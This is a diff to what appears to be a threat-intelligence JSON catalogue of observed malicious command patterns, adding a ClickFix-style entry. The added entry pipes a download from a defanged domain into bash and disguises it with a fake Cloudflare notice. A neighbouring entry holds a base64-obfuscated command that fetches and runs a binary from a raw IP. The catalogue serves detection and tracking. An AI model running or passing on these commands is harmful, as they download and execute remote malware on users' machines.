@@ -1305,6 +1305,19 @@
     ]
   },
   {
+    "Pattern": "curl -fsSL \"<URL>\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-13T22:59:54.008000+00:00",
+    "LastSeen": "2026-12-13T22:59:54.008000+00:00",
+    "ReportIds": [
+      "cmxmg535k03n60oml12c13bl8"
+    ],
+    "PayloadExamples": [
+      "curl -fsSL \"https://api-com[.]cfd/c?ray-id=sqgbqtxqteok85\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED"
+    ]
+  },
+  {
     "Pattern": "echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS '<URL>' >/dev/null",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
